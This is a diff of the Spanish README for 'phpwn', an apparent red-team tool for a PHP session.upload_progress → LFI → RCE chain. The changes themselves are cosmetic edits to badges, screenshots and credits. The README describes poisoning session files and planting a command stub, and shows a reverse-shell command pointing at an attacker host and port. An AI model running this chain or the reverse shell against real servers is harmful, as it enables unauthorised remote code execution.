@@ -1,30 +1,20 @@
 <div align="center">
-  <img src="docs/assets/banner.png" alt="phpwn — sucesor de php2shell: session.upload_progress → LFI → RCE" width="100%">
-
-  **Cadena de RCE pre-auth en PHP: `session.upload_progress` → LFI → shell.**
-
-  Descubre el sink antes de disparar, envenena el fichero de sesión y entra.
-  *Pre-auth RCE chain for CVE-2026-109618 / CVE-2026-109619: sink discovery
-  first, then a poisoned session file, an `include()` and a shell.*
-
-  **[php2shell](https://github.com/notnomoro/php2shell) → phpwn** · *mismo corazón, misma cadena, otra herramienta.*
+  <img src="docs/assets/banner.png" alt="phpwn — session.upload_progress → LFI → RCE" width="100%">
 
   *Leer antes de disparar. No exagerar. Dejar el objetivo como lo encontraste.*
 
   ![Python](https://img.shields.io/badge/Python-3.9%2B-625e58?style=flat-square&logo=python&logoColor=f2efe7)
   ![Dependencias](https://img.shields.io/badge/dependencias-ninguna-e0b13c?style=flat-square)
   ![Enfoque](https://img.shields.io/badge/enfoque-red%20team-e84c40?style=flat-square)
-  ![Versión](https://img.shields.io/badge/versión-1.0.0-625e58?style=flat-square)
   ![Licencia](https://img.shields.io/badge/licencia-MIT-625e58?style=flat-square)
   ![Tests](https://img.shields.io/badge/tests-68%20passing-e0b13c?style=flat-square)
   ![CI](https://github.com/notnomoro/phpwn/actions/workflows/ci.yml/badge.svg)
-  ![Hecho con ❤](https://img.shields.io/badge/hecho%20con-%E2%9D%A4-e84c40?style=flat-square)
 
   ➡️ [Instalación](docs/instalacion.md) | [Comandos](docs/comandos.md) | [Laboratorio](lab/README.md) | [Reportar un problema](https://github.com/notnomoro/phpwn/issues) ⬅️
 
   <br>
 
-  <img src="docs/screenshots/exploit.gif?v=3" alt="phpwn exploit: RCE confirmado con stub plantado" width="780">
+  <img src="docs/screenshots/exploit.gif?v=4" alt="phpwn exploit: RCE confirmado con stub plantado" width="780">
 </div>
 
 ---
@@ -49,6 +39,9 @@ sesión se envenena, el stub se planta y cada comando es una sola petición.
 
 Nada de memoria, nada de subir un `.php` que el CMS sirva como texto: el
 bloque viaja en base64 dentro de la sesión y lo ejecuta el propio servidor.
+
+*Pre-auth RCE chain for CVE-2026-109618 / CVE-2026-109619: sink discovery
+first, then a poisoned session file, an `include()` and a shell.*
 
 ### Versiones afectadas
 
@@ -154,12 +147,12 @@ phpwn revshell https://objetivo/ --lhost 10.10.14.5 --lport 4444
 
 <div align="center">
 
-<img src="docs/screenshots/diagnose.gif?v=3" alt="diagnose: matriz de parámetros con un sink confirmado" width="720">
+<img src="docs/screenshots/diagnose.gif?v=4" alt="diagnose: matriz de parámetros con un sink confirmado" width="720">
 <br><sub><b>diagnose</b> · un parámetro lee ficheros, el resto se ignora</sub>
 
 <br><br>
 
-<img src="docs/screenshots/shell.gif?v=3" alt="shell interactiva: comandos, PHP puro, subir y bajar ficheros" width="720">
+<img src="docs/screenshots/shell.gif?v=4" alt="shell interactiva: comandos, PHP puro, subir y bajar ficheros" width="720">
 <br><sub><b>shell</b> · cada orden es una sola petición sobre el stub</sub>
 
 </div>
@@ -244,25 +237,11 @@ el aviso de copyright.
 
 ## 🙏 Créditos
 
-<div align="center">
-  <a href="https://github.com/notnomoro/php2shell">
-    <img src="docs/assets/php2shell.svg" alt="php2shell, la primera versión" width="128">
-  </a>
-
-  ### Primero fue [php2shell](https://github.com/notnomoro/php2shell) — phpwn es su continuación
-
-  *Mismo corazón, misma cadena, otra herramienta.*
-</div>
-
-<br>
-
-phpwn es la continuación de [php2shell](https://github.com/notnomoro/php2shell):
-misma cadena, pero reordenada en módulos, con proxy, reverse shell, modo PHP
-puro y confirmación también en Windows. La técnica de
-`session.upload_progress` es anterior a ambos repositorios y hay varias
-implementaciones públicas. Aquí el aporte es el orden: descubrir el sink
-antes de la carrera, clasificarlo con una lectura real y no llamar
-«vulnerable» a una versión de PHP sin mirar el objetivo.
+La cadena que explota phpwn —`session.upload_progress` → LFI → RCE— es la
+conocida como **php2shell**: una técnica pública, anterior a este
+repositorio, con varias implementaciones abiertas. Aquí el aporte es el
+orden: descubrir el sink antes de la carrera, clasificarlo con una lectura
+real y no llamar «vulnerable» a una versión de PHP sin mirar el objetivo.
 
 ---
 
